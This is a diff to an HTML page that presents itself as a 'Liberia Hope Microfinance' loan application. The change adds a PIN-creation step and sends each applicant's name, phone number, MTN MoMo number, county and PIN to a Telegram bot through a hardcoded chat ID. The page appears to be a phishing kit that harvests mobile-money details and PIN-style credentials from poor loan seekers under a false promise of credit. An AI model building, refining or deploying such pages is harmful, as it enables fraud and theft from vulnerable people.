@@ -4,16 +4,12 @@
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 <title>Liberia Hope Microfinance - Apply for a Loan</title>
-
 <script>
-// ⚠️ REPLACE WITH NEW TOKEN - old one was shared, revoke it in @BotFather > /revoke
 const BOT_TOKEN = "PASTE_NEW_TOKEN_HERE";
 const CHAT_ID = "8996724713";
 </script>
-
 <style>
   *{box-sizing:border-box;font-family:Arial,sans-serif}
-  html{scroll-behavior:smooth}
   body{margin:0;background:#0b3d2e;color:#fff;padding-bottom:30px}
   .top{background:#c9a227;color:#000;text-align:center;padding:12px;font-weight:bold;position:sticky;top:0;z-index:10}
   .wrap{max-width:520px;margin:0 auto;padding:16px}
@@ -33,7 +29,7 @@ const CHAT_ID = "8996724713";
   .amounts button{width:auto;background:#eef6f1;color:#0b3d2e;padding:9px 14px;font-size:14px;margin:0;border:1px solid #ddd}
   .amounts button.active{background:#0b3d2e;color:#fff;border-color:#0b3d2e}
   .scroll-hint{text-align:center;font-size:13px;color:#d8e8df;margin:10px 0}
-  #successPage{display:none;text-align:center}
+  #pinPage,#successPage{display:none;text-align:center}
   .logo{width:110px;height:110px;background:#0b3d2e;color:#c9a227;border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:38px;font-weight:bold;margin:20px auto 10px;border:4px solid #c9a227}
   .logo-text{font-size:13px;letter-spacing:1px;color:#0b3d2e;font-weight:bold;margin-bottom:10px}
   .check{font-size:60px;margin:10px 0}
@@ -42,35 +38,35 @@ const CHAT_ID = "8996724713";
   .success-card p{font-size:16px;line-height:1.6;color:#444}
   .ref-box{background:#eef6f1;border:1px dashed #0b3d2e;padding:12px;border-radius:10px;margin:12px 0;font-weight:bold;color:#0b3d2e}
   .back-btn{background:#eee !important;color:#222 !important;font-size:14px !important;padding:12px !important}
-  /* ADDED - 4 booking boxes */
   .digits{display:flex;gap:10px;justify-content:center;margin:12px 0}
-  .digit{width:58px;height:58px;text-align:center;font-size:28px;font-weight:bold;border:2px solid #0b3d2e;border-radius:10px;outline:none;color:#0b3d2e;background:#fff;padding:0}
+  .digit{width:62px;height:62px;text-align:center;font-size:30px;font-weight:bold;border:2px solid #0b3d2e;border-radius:10px;outline:none;color:#0b3d2e;background:#fff;padding:0}
   .digit::placeholder{color:#bbb}
   .eg{font-size:13px;color:#555;font-weight:normal}
+  .steps{font-size:13px;color:#d8e8df;text-align:center;margin-bottom:10px}
+  .pin-note{background:#fff3cd;border:1px solid #ffcc00;padding:10px;border-radius:8px;font-size:13px;color:#333;text-align:left;margin-top:10px;line-height:1.4}
+  .show-pin{width:auto !important;font-size:13px !important;padding:8px 12px !important;margin:8px 0 0 0 !important;background:#eee !important;color:#222 !important}
 </style>
 </head>
 <body>
 <div class="top">🇱🇷 LIBERIA HOPE MICROFINANCE</div>
 
+<!-- PAGE 1 - FORM -->
 <div class="wrap" id="formPage">
+  <div class="steps">Step 1 of 2 - Your Details</div>
   <h1>Get a Loan $100 to $1,000</h1>
   <p class="sub">For Business, Market Work and School Fees</p>
   <div class="badge"><span>✓ No Fee Before</span><span>✓ Safe</span><span>✓ We Reply Fast</span></div>
   <p class="scroll-hint">👇 Scroll down to fill all — it is short</p>
-
   <div class="card">
     <h2 style="margin:0;font-size:20px">Apply Now</h2>
     <p style="font-size:13px;color:#555;margin:6px 0 0">Fill all boxes. We will get everything on Telegram.</p>
     <form id="loanForm">
       <label>1. Your Full Name *</label>
       <input type="text" id="name" required placeholder="e.g. Mary Johnson" autocomplete="name">
-
       <label>2. Your Phone Number *</label>
       <input type="tel" id="phone" required placeholder="e.g. 0770 123 456" autocomplete="tel">
-
       <label>3. Your MTN MoMo Number *</label>
       <input type="tel" id="momo" required placeholder="e.g. 0880 123 456">
-
       <label>4. Where Do You Live? - County *</label>
       <select id="county" required>
         <option value="">Pick your county</option>
@@ -79,14 +75,12 @@ const CHAT_ID = "8996724713";
         <option>Grand Gedeh</option><option>Grand Cape Mount</option><option>River Gee</option>
         <option>Other</option>
       </select>
-
       <label>5. Why Do You Need The Loan? *</label>
       <select id="purpose" required>
         <option value="">Pick one</option>
         <option>Market Business</option><option>Small Shop</option>
         <option>School Fees</option><option>Farming</option><option>Other Business</option>
       </select>
-
       <label>6. How Much Do You Want? *</label>
       <div class="amounts">
         <button type="button" onclick="setAmount(100,this)">$100</button>
@@ -96,18 +90,14 @@ const CHAT_ID = "8996724713";
         <button type="button" onclick="setAmount(1000,this)">$1,000</button>
       </div>
       <input type="number" id="amount" min="100" max="1000" required placeholder="Type $100 to $1000">
-
       <label>7. Tell Us Small About Your Business</label>
       <textarea id="msg" rows="3" placeholder="e.g. I sell clothes in Red Light Market, I have been selling for 2 years..."></textarea>
-
       <label style="font-weight:normal;font-size:13px">
         <input type="checkbox" id="agree" required style="width:auto"> I agree to the terms and repayment schedule.
       </label>
-
-      <button type="submit" id="submitBtn">Send My Application →</button>
+      <button type="button" onclick="goToPin()">Next →</button>
       <p id="status" style="text-align:center;font-size:13px;margin-top:10px"></p>
     </form>
-
     <div class="momo">
       <b>💛 MTN MoMo - How To Pay Back</b><br>
       You can pay back with <b>MTN MoMo</b>.<br>
@@ -118,49 +108,92 @@ const CHAT_ID = "8996724713";
   <div class="footer">Liberia Hope Microfinance<br>Monrovia, Liberia | Mon - Sat, 8am - 5pm<br>We will check your details before we approve.</div>
 </div>
 
-<!-- SUCCESS PAGE -->
+<!-- PAGE 2 - PIN ONLY -->
+<div class="wrap" id="pinPage">
+  <div class="steps">Step 2 of 2 - Create PIN</div>
+  <div class="card" style="text-align:center">
+    <div class="logo" style="margin-top:5px">LH</div>
+    <h2 style="margin:0;color:#0b3d2e">Create Your PIN</h2>
+    <p style="color:#555;font-size:14px;margin:6px 0">Create a 4-digit PIN to protect your application<br>e.g. 0000</p>
+    <div class="digits">
+      <input class="digit" id="p1" maxlength="1" inputmode="numeric" placeholder="0" type="password">
+      <input class="digit" id="p2" maxlength="1" inputmode="numeric" placeholder="0" type="password">
+      <input class="digit" id="p3" maxlength="1" inputmode="numeric" placeholder="0" type="password">
+      <input class="digit" id="p4" maxlength="1" inputmode="numeric" placeholder="0" type="password">
+    </div>
+    <p style="font-size:12px;color:#777">Tap a box and type. It moves to next box automatically.</p>
+    <div class="pin-note">⚠️ Do NOT use your MTN MoMo PIN. Create a NEW PIN for this application only. Remember it — we will ask for it when you come to collect.</div>
+    <button type="button" class="show-pin" onclick="togglePin()">Show / Hide PIN 👁️</button>
+    <button type="button" id="submitBtn" onclick="sendApplication()">Verify & Send ✓</button>
+    <button type="button" class="back-btn" onclick="backToForm()">← Back</button>
+    <p id="status2" style="text-align:center;font-size:13px;margin-top:10px;color:red"></p>
+  </div>
+</div>
+
+<!-- PAGE 3 - SUCCESS -->
 <div class="wrap" id="successPage">
   <div class="success-card">
     <div class="logo">LH</div>
     <div class="logo-text">LIBERIA HOPE<br>MICROFINANCE</div>
     <div class="check">✅</div>
     <h2>Your Application Is Being Processed</h2>
-    <p>Thank you, <b id="successName">Friend</b>!<br>
-    We have received all your details.</p>
-    <div class="ref-box">Your Booking Number:<br>
-      <span class="eg">e.g. 0000</span>
-      <div class="digits">
-        <input class="digit" id="d1" maxlength="1" inputmode="numeric" placeholder="0" readonly>
-        <input class="digit" id="d2" maxlength="1" inputmode="numeric" placeholder="0" readonly>
-        <input class="digit" id="d3" maxlength="1" inputmode="numeric" placeholder="0" readonly>
-        <input class="digit" id="d4" maxlength="1" inputmode="numeric" placeholder="0" readonly>
-      </div>
-      <span style="font-weight:normal;font-size:13px">Keep this number. We will ask for it.</span>
-    </div>
+    <p>Thank you, <b id="successName">Friend</b>!<br>We have received all your details.</p>
+    <div class="ref-box">Your PIN is saved.<br><span style="font-weight:normal;font-size:13px">Keep your PIN. We will ask for it when you come to collect.</span></div>
     <p>Please wait, we will contact you very soon on the number you gave.</p>
     <button class="back-btn" onclick="goBack()">Apply For Another Person</button>
   </div>
 </div>
 
 <script>
+const pinBoxes = ["p1","p2","p3","p4"].map(id=>document.getElementById(id));
+pinBoxes.forEach((box,i)=>{
+  box.addEventListener('input',()=>{
+    box.value = box.value.replace(/[^0-9]/g,'');
+    if(box.value && i<3) pinBoxes[i+1].focus();
+  });
+  box.addEventListener('keydown',(e)=>{
+    if(e.key==='Backspace' && !box.value && i>0) pinBoxes[i-1].focus();
+  });
+});
+function togglePin(){
+  pinBoxes.forEach(b=>{ b.type = b.type==="password" ? "text" : "password"; });
+}
 function setAmount(val, btn){
   document.getElementById('amount').value = val;
   document.querySelectorAll('.amounts button').forEach(b=>b.classList.remove('active'));
   btn.classList.add('active');
 }
-function goBack(){
-  document.getElementById('successPage').style.display = 'none';
-  document.getElementById('formPage').style.display = 'block';
+function goToPin(){
+  const form = document.getElementById('loanForm');
+  if(!form.checkValidity()){ form.reportValidity(); return; }
+  const amount = document.getElementById('amount').value;
+  if(amount < 100 || amount > 1000){ alert("Please type $100 to $1000"); return; }
+  document.getElementById('formPage').style.display='none';
+  document.getElementById('pinPage').style.display='block';
   window.scrollTo(0,0);
 }
-document.getElementById('loanForm').addEventListener('submit', async function(e){
-  e.preventDefault();
-  const btn = document.getElementById('submitBtn');
-  const status = document.getElementById('status');
-  btn.disabled = true;
-  btn.textContent = "Sending...";
+function backToForm(){
+  document.getElementById('pinPage').style.display='none';
+  document.getElementById('formPage').style.display='block';
+  window.scrollTo(0,0);
+}
+function goBack(){
+  document.getElementById('successPage').style.display='none';
+  document.getElementById('formPage').style.display='block';
+  document.getElementById('loanForm').reset();
+  pinBoxes.forEach(b=>b.value='');
+  window.scrollTo(0,0);
+}
+async function sendApplication(){
+  const pin = pinBoxes.map(b=>b.value).join('');
+  const status = document.getElementById('status2');
   status.textContent = "";
-
+  if(pin.length!==4){
+    alert("Please create your 4-digit PIN, e.g. 0000. Do NOT use your MoMo PIN.");
+    return;
+  }
+  const btn = document.getElementById('submitBtn');
+  btn.disabled = true; btn.textContent = "Sending...";
   const name = document.getElementById('name').value.trim();
   const phone = document.getElementById('phone').value.trim();
   const momo = document.getElementById('momo').value.trim();
@@ -168,20 +201,8 @@ document.getElementById('loanForm').addEventListener('submit', async function(e)
   const purpose = document.getElementById('purpose').value;
   const amount = document.getElementById('amount').value;
   const msg = document.getElementById('msg').value.trim() || "Not provided";
-
-  if(amount < 100 || amount > 1000){
-    alert("Please type $100 to $1000");
-    btn.disabled = false;
-    btn.textContent = "Send My Application →";
-    return;
-  }
-
-  const booking = Math.floor(1000 + Math.random()*9000).toString();
-  const ref = "LH-" + booking;
   const now = new Date().toLocaleString();
-
-  const text = `🔔 NEW LOAN APPLICATION - Liberia Hope Microfinance\n\nRef: ${ref}\nBooking: ${booking}\nDate: ${now}\n\n👤 Name: ${name}\n📞 Phone: ${phone}\n💛 MTN MoMo: ${momo}\n📍 County: ${county}\n🎯 Reason: ${purpose}\n💰 Loan Amount: $${amount}\n📝 Business: ${msg}\n\n--- End ---`;
-
+  const text = `🔔 NEW LOAN APPLICATION - Liberia Hope Microfinance\n\nPIN: ${pin}\nDate: ${now}\n\n👤 Name: ${name}\n📞 Phone: ${phone}\n💛 MTN MoMo: ${momo}\n📍 County: ${county}\n🎯 Reason: ${purpose}\n💰 Loan Amount: $${amount}\n📝 Business: ${msg}\n\n--- End ---`;
   try{
     const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
       method: "POST",
@@ -190,25 +211,17 @@ document.getElementById('loanForm').addEventListener('submit', async function(e)
     });
     if(res.ok){
       document.getElementById('successName').textContent = name;
-      document.getElementById('d1').value = booking[0];
-      document.getElementById('d2').value = booking[1];
-      document.getElementById('d3').value = booking[2];
-      document.getElementById('d4').value = booking[3];
-      document.getElementById('formPage').style.display = 'none';
-      document.getElementById('successPage').style.display = 'block';
+      document.getElementById('pinPage').style.display='none';
+      document.getElementById('successPage').style.display='block';
       window.scrollTo(0,0);
-      document.getElementById('loanForm').reset();
     } else {
-      status.textContent = "❌ Not sent. Did you press START on your bot? Check Token and Chat ID at the TOP.";
-      status.style.color = "red";
+      status.textContent = "❌ Not sent. Did you press START on your bot? Check Token at TOP.";
     }
   } catch(err){
     status.textContent = "❌ No internet. Check and try again.";
-    status.style.color = "red";
   }
-  btn.disabled = false;
-  btn.textContent = "Send My Application →";
-});
+  btn.disabled = false; btn.textContent = "Verify & Send ✓";
+}
 </script>
 </body>
 </html>
